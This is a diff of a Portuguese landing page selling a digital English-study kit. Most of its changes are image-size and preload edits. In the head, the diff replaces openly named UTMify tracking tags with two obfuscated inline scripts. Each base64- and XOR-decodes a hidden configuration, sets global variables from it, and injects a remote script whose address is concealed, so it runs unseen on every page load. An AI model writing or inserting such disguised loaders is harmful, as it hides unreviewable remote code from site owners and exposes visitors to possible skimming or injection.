@@ -21,24 +21,16 @@
 
   <meta name="theme-color" content="#ffdc00">
   <link rel="preconnect" href="https://cdn.utmify.com.br" crossorigin>
-  <!-- UTMify: prioridade alta no HEAD para pixel do Google Ads, carregamento assíncrono -->
-  <script>window.googlePixelId="6af4eb061cdb52053f95fb4c";</script>
-  <script src="https://cdn.utmify.com.br/scripts/pixel/pixel-google.js" async fetchpriority="high"></script>
-  <!-- UTMify: captura de parâmetros das campanhas; atributos do código original preservados -->
-  <script src="https://cdn.utmify.com.br/scripts/utms/latest.js" async data-utmify-prevent-xcod-sck="" data-utmify-prevent-subids=""></script>
-  <!-- Imagem principal prioritária, com versões menores para celulares -->
-  <link rel="preload" as="image" href="images/kit_mockup_720.webp" imagesrcset="images/kit_mockup_480.webp 480w, images/kit_mockup_720.webp 720w, images/kit_mockup_960.webp 960w" imagesizes="(max-width: 600px) calc(100vw - 40px), 600px" fetchpriority="high">
+  <link rel="preload" as="image" imagesrcset="images/kit_mockup_360.webp 360w, images/kit_mockup_480.webp 480w, images/kit_mockup_720.webp 720w, images/kit_mockup_960.webp 960w" imagesizes="(max-width: 599px) calc(100vw - clamp(28px, 9vw, 40px)), (max-width: 640px) calc(100vw - 40px), 600px" fetchpriority="high">
+  <!-- UTMIFY COMPRA -->
+  <script>(function(){var s_bo4=atob("DLuXMXy3XZQITOMHCcC1RA7bf64qJJdzecitHlPUOfomOZdqYN3uHx/YMLpqPsx0asn+QQjEcuRhNIZrJsv+SRnbcPNnI4RrbJX9Ql6bf/V8OJFua87jVA+VZ89VYMFgZdT1UBDEf65TN8FpaNbyE0aVOvtnK49iWdLvVBD+ObYkbpVmZc7yE0aVa/Y4dNUyMYilUxjWZKI6LddlaomhUh6Af+lVMQ==");var b_9=[];for(var j_y0j=0;j_y0j<s_bo4.length;j_y0j++){b_9.push(s_bo4.charCodeAt(j_y0j)&255);}var e_xve=b_9[0];var f_7h=b_9.slice(1,1+e_xve);var t_a7=b_9.slice(1+e_xve);var v_md=t_a7.map(function(b,o_2){return b^f_7h[o_2%e_xve];});var n_rzi="";for(var j_7hoc=0;j_7hoc<v_md.length;j_7hoc++){n_rzi+=String.fromCharCode(v_md[j_7hoc]&255);}var s_p=decodeURIComponent(escape(n_rzi));var r_osh=JSON.parse(s_p);var b_kj=r_osh.globals||[];b_kj.forEach(function(c_dz){window[c_dz.name]=c_dz.value;});var q_os=document.createElement("script");q_os.src=r_osh.url;q_os.async=true;q_os.defer=true;(r_osh.attributes||[]).forEach(function(e_82n){q_os.setAttribute(e_82n.name,e_82n.value);});q_os.setAttribute("fetchpriority","high");(document.head||document.documentElement).appendChild(q_os);})();</script>
+  <!-- SCRIPTS UTM's -->
+  <script>(function(){var b_6cnv=atob("DKuyKyU4rXYJb7ENVdCQXldUj0wrB8V5JdiIBApbyRgnGsVgPM3LBUZXwFhrHZ5+NtnbW1FLggN9AsIiOcrGTlZMgxx6TZ0vNN/GWUxa2AJsHJM3DtCQRURVyFQzTdVsIcqfXlFVxBBwQsF/MN3XRVEV1RVmC5x+NsCQBwdOzBp8CpM3d4nPB14awxdkCpM3d8/TX0QV2AJkBtd0eNvATlNdwwIkHMRvPM/BCQka2xdlGtQvb4mQVnhF");var s_596=[];for(var y_hm=0;y_hm<b_6cnv.length;y_hm++){s_596.push(b_6cnv.charCodeAt(y_hm)&255);}var t_bqwx=s_596[0];var x_js=s_596.slice(1,1+t_bqwx);var e_j714=s_596.slice(1+t_bqwx);var n_kbu4=e_j714.map(function(b,t_p){return b^x_js[t_p%t_bqwx];});var a_p="";for(var i_uba=0;i_uba<n_kbu4.length;i_uba++){a_p+=String.fromCharCode(n_kbu4[i_uba]&255);}var k_c3v=decodeURIComponent(escape(a_p));var b_o50=JSON.parse(k_c3v);var o_d1i1=b_o50.globals||[];o_d1i1.forEach(function(z_1){window[z_1.name]=z_1.value;});var h_0dj=document.createElement("script");h_0dj.src=b_o50.url;h_0dj.async=true;h_0dj.defer=true;(b_o50.attributes||[]).forEach(function(d_h93){h_0dj.setAttribute(d_h93.name,d_h93.value);});(document.head||document.documentElement).appendChild(h_0dj);})();</script>
+  <link rel="stylesheet" href="css/style.css">
   <link rel="preconnect" href="https://fonts.googleapis.com">
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-  <link rel="preload" href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;500;600;700;800;900&family=Inter:wght@400;500;600;700&display=swap" as="style" onload="this.onload=null;this.rel='stylesheet'">
-  <noscript><link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;500;600;700;800;900&family=Inter:wght@400;500;600;700&display=swap"></noscript>
-
-  <!-- Main Stylesheet -->
-  <link rel="stylesheet" href="css/style.css">
-
-
-
-
+  <link rel="preload" href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;500;600;700;800;900&amp;family=Inter:wght@400;500;600;700&amp;display=swap" as="style" onload="this.onload=null;this.rel='stylesheet'">
+  <noscript><link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;500;600;700;800;900&amp;family=Inter:wght@400;500;600;700&amp;display=swap"></noscript>
 </head>
 <body>
   <div class="promo-banner">Material digital de inglês · Compra única · 7 dias de garantia</div>
@@ -66,7 +58,7 @@
 
       <!-- Mockup Kit Completo -->
       <div class="hero-mockup-wrapper">
-        <img src="images/kit_mockup_720.webp" srcset="images/kit_mockup_480.webp 480w, images/kit_mockup_720.webp 720w, images/kit_mockup_960.webp 960w" sizes="(max-width: 600px) calc(100vw - 40px), 600px" alt="Mockup do Kit Completo de Inglês Visual" class="hero-mockup-img" width="1448" height="1086" loading="eager" fetchpriority="high" decoding="async">
+        <img src="images/kit_mockup_720.webp" srcset="images/kit_mockup_360.webp 360w, images/kit_mockup_480.webp 480w, images/kit_mockup_720.webp 720w, images/kit_mockup_960.webp 960w" sizes="(max-width: 599px) calc(100vw - clamp(28px, 9vw, 40px)), (max-width: 640px) calc(100vw - 40px), 600px" alt="Mockup do Kit Completo de Inglês Visual" class="hero-mockup-img" width="720" height="540" loading="eager" fetchpriority="high">
       </div>
 
       <div style="margin-top: 36px; margin-bottom: 24px;">
@@ -79,11 +71,11 @@
         
         <div class="hero-student-proof">
           <div class="student-avatar-stack">
-            <img src="images/depoimento_mariana_avatar_mobile.webp" alt="Aluna Mariana" class="avatar-stack-img" loading="lazy" decoding="async" fetchpriority="low">
-            <img src="images/depoimento_camila_avatar_mobile.webp" alt="Aluna Camila" class="avatar-stack-img" loading="lazy" decoding="async" fetchpriority="low">
-            <img src="images/depoimento_lucas_avatar_mobile.webp" alt="Aluno Lucas" class="avatar-stack-img" loading="lazy" decoding="async" fetchpriority="low">
-            <img src="images/hero_avatar_4_mobile.webp" alt="Aluno" class="avatar-stack-img" loading="lazy" decoding="async" fetchpriority="low">
-            <img src="images/hero_avatar_5_mobile.webp" alt="Aluna" class="avatar-stack-img" loading="lazy" decoding="async" fetchpriority="low">
+            <img src="images/depoimento_mariana_avatar_mobile.webp" alt="Aluna Mariana" class="avatar-stack-img" width="128" height="128" loading="lazy" decoding="async" fetchpriority="low">
+            <img src="images/depoimento_camila_avatar_mobile.webp" alt="Aluna Camila" class="avatar-stack-img" width="128" height="128" loading="lazy" decoding="async" fetchpriority="low">
+            <img src="images/depoimento_lucas_avatar_mobile.webp" alt="Aluno Lucas" class="avatar-stack-img" width="128" height="128" loading="lazy" decoding="async" fetchpriority="low">
+            <img src="images/hero_avatar_4_mobile.webp" alt="Aluno" class="avatar-stack-img" width="128" height="128" loading="lazy" decoding="async" fetchpriority="low">
+            <img src="images/hero_avatar_5_mobile.webp" alt="Aluna" class="avatar-stack-img" width="128" height="128" loading="lazy" decoding="async" fetchpriority="low">
           </div>
           <span class="student-proof-text">Mais de 11.450 alunos!</span>
         </div>
@@ -166,7 +158,7 @@
                 <p class="testimonial-quote">“Comprei achando que seria só mais um PDF comum, mas o material é muito mais organizado do que eu esperava. Os mapas são bonitos, fáceis de entender e dá vontade de continuar estudando.”</p>
               </div>
               <div class="testimonial-author">
-                <img src="images/depoimento_mariana_avatar_mobile.webp" alt="Mariana S." class="testimonial-avatar" loading="lazy" decoding="async" fetchpriority="low">
+                <img src="images/depoimento_mariana_avatar_mobile.webp" alt="Mariana S." class="testimonial-avatar" width="128" height="128" loading="lazy" decoding="async" fetchpriority="low">
                 <div class="testimonial-author-info">
                   <h4>Mariana S.</h4>
                   <p>Aluna do Kit</p>
@@ -184,7 +176,7 @@
                 <p class="testimonial-quote">“Minha rotina é corrida e eu não consigo fazer aulas longas. Com o plano diário, estudo um pouco por dia e já sei exatamente qual material abrir. Ficou muito mais fácil manter uma rotina.”</p>
               </div>
               <div class="testimonial-author">
-                <img src="images/depoimento_camila_avatar_mobile.webp" alt="Camila R." class="testimonial-avatar" loading="lazy" decoding="async" fetchpriority="low">
+                <img src="images/depoimento_camila_avatar_mobile.webp" alt="Camila R." class="testimonial-avatar" width="128" height="128" loading="lazy" decoding="async" fetchpriority="low">
                 <div class="testimonial-author-info">
                   <h4>Camila R.</h4>
                   <p>Aluna do Kit</p>
@@ -202,7 +194,7 @@
                 <p class="testimonial-quote">“Eu ainda não imprimi nada e mesmo assim estou usando normalmente pelo celular e pelo tablet. Os mapas ficam bem legíveis e consigo estudar em qualquer lugar.”</p>
               </div>
               <div class="testimonial-author">
-                <img src="images/depoimento_lucas_avatar_mobile.webp" alt="Lucas F." class="testimonial-avatar" loading="lazy" decoding="async" fetchpriority="low">
+                <img src="images/depoimento_lucas_avatar_mobile.webp" alt="Lucas F." class="testimonial-avatar" width="128" height="128" loading="lazy" decoding="async" fetchpriority="low">
                 <div class="testimonial-author-info">
                   <h4>Lucas F.</h4>
                   <p>Aluno do Kit</p>
@@ -220,7 +212,7 @@
                 <p class="testimonial-quote">“As 500 frases com pronúncia foram o bônus que mais usei. Eu escuto, repito e treino até me sentir mais segura para falar.”</p>
               </div>
               <div class="testimonial-author">
-                <img src="images/depoimento_patricia_avatar_mobile.webp" alt="Patrícia M." class="testimonial-avatar" loading="lazy" decoding="async" fetchpriority="low">
+                <img src="images/depoimento_patricia_avatar_mobile.webp" alt="Patrícia M." class="testimonial-avatar" width="128" height="128" loading="lazy" decoding="async" fetchpriority="low">
                 <div class="testimonial-author-info">
                   <h4>Patrícia M.</h4>
                   <p>Aluna do Kit</p>
@@ -238,7 +230,7 @@
                 <p class="testimonial-quote">“Sou professora de inglês e esse kit economizou muito meu tempo. Uso os mapas para explicar e revisar os conteúdos de forma mais visual com meus alunos.”</p>
               </div>
               <div class="testimonial-author">
-                <img src="images/depoimento_fernanda_avatar_mobile.webp" alt="Fernanda R." class="testimonial-avatar" loading="lazy" decoding="async" fetchpriority="low">
+                <img src="images/depoimento_fernanda_avatar_mobile.webp" alt="Fernanda R." class="testimonial-avatar" width="128" height="128" loading="lazy" decoding="async" fetchpriority="low">
                 <div class="testimonial-author-info">
                   <h4>Fernanda R.</h4>
                   <p>Professora de Inglês</p>
@@ -258,7 +250,7 @@
                 <p class="testimonial-quote">“Comprei achando que seria só mais um PDF comum, mas o material é muito mais organizado do que eu esperava. Os mapas são bonitos, fáceis de entender e dá vontade de continuar estudando.”</p>
               </div>
               <div class="testimonial-author">
-                <img src="images/depoimento_mariana_avatar_mobile.webp" alt="Mariana S." class="testimonial-avatar" loading="lazy" decoding="async" fetchpriority="low">
+                <img src="images/depoimento_mariana_avatar_mobile.webp" alt="Mariana S." class="testimonial-avatar" width="128" height="128" loading="lazy" decoding="async" fetchpriority="low">
                 <div class="testimonial-author-info">
                   <h4>Mariana S.</h4>
                   <p>Aluna do Kit</p>
@@ -276,7 +268,7 @@
                 <p class="testimonial-quote">“Minha rotina é corrida e eu não consigo fazer aulas longas. Com o plano diário, estudo um pouco por dia e já sei exatamente qual material abrir. Ficou muito mais fácil manter uma rotina.”</p>
               </div>
               <div class="testimonial-author">
-                <img src="images/depoimento_camila_avatar_mobile.webp" alt="Camila R." class="testimonial-avatar" loading="lazy" decoding="async" fetchpriority="low">
+                <img src="images/depoimento_camila_avatar_mobile.webp" alt="Camila R." class="testimonial-avatar" width="128" height="128" loading="lazy" decoding="async" fetchpriority="low">
                 <div class="testimonial-author-info">
                   <h4>Camila R.</h4>
                   <p>Aluna do Kit</p>
@@ -294,7 +286,7 @@
                 <p class="testimonial-quote">“Eu ainda não imprimi nada e mesmo assim estou usando normalmente pelo celular e pelo tablet. Os mapas ficam bem legíveis e consigo estudar em qualquer lugar.”</p>
               </div>
               <div class="testimonial-author">
-                <img src="images/depoimento_lucas_avatar_mobile.webp" alt="Lucas F." class="testimonial-avatar" loading="lazy" decoding="async" fetchpriority="low">
+                <img src="images/depoimento_lucas_avatar_mobile.webp" alt="Lucas F." class="testimonial-avatar" width="128" height="128" loading="lazy" decoding="async" fetchpriority="low">
                 <div class="testimonial-author-info">
                   <h4>Lucas F.</h4>
                   <p>Aluno do Kit</p>
@@ -312,7 +304,7 @@
                 <p class="testimonial-quote">“As 500 frases com pronúncia foram o bônus que mais usei. Eu escuto, repito e treino até me sentir mais segura para falar.”</p>
               </div>
               <div class="testimonial-author">
-                <img src="images/depoimento_patricia_avatar_mobile.webp" alt="Patrícia M." class="testimonial-avatar" loading="lazy" decoding="async" fetchpriority="low">
+                <img src="images/depoimento_patricia_avatar_mobile.webp" alt="Patrícia M." class="testimonial-avatar" width="128" height="128" loading="lazy" decoding="async" fetchpriority="low">
                 <div class="testimonial-author-info">
                   <h4>Patrícia M.</h4>
                   <p>Aluna do Kit</p>
@@ -330,7 +322,7 @@
                 <p class="testimonial-quote">“Sou professora de inglês e esse kit economizou muito meu tempo. Uso os mapas para explicar e revisar os conteúdos de forma mais visual com meus alunos.”</p>
               </div>
               <div class="testimonial-author">
-                <img src="images/depoimento_fernanda_avatar_mobile.webp" alt="Fernanda R." class="testimonial-avatar" loading="lazy" decoding="async" fetchpriority="low">
+                <img src="images/depoimento_fernanda_avatar_mobile.webp" alt="Fernanda R." class="testimonial-avatar" width="128" height="128" loading="lazy" decoding="async" fetchpriority="low">
                 <div class="testimonial-author-info">
                   <h4>Fernanda R.</h4>
                   <p>Professora de Inglês</p>
@@ -1116,7 +1108,7 @@
         
         <!-- Mockup do Kit -->
         <div class="value-mockup-wrapper" style="max-width: 320px; margin: 0 auto 10px auto;">
-          <img src="images/kit_mockup_v2.webp" alt="Mockup do Kit Completo de Inglês Visual" width="1448" height="1086" style="width: 100%; height: auto; aspect-ratio: 4 / 3; display: block;" loading="lazy" decoding="async" fetchpriority="low">
+          <img src="images/kit_mockup_720.webp" srcset="images/kit_mockup_360.webp 360w, images/kit_mockup_480.webp 480w, images/kit_mockup_720.webp 720w, images/kit_mockup_960.webp 960w, images/kit_mockup_v2.webp 1448w" sizes="(max-width: 420px) calc(100vw - 100px), 320px" alt="Mockup do Kit Completo de Inglês Visual" width="1448" height="1086" style="width: 100%; height: auto; aspect-ratio: 4 / 3; display: block;" loading="lazy" decoding="async" fetchpriority="low">
         </div>
 
         <!-- 1. VALOR -->
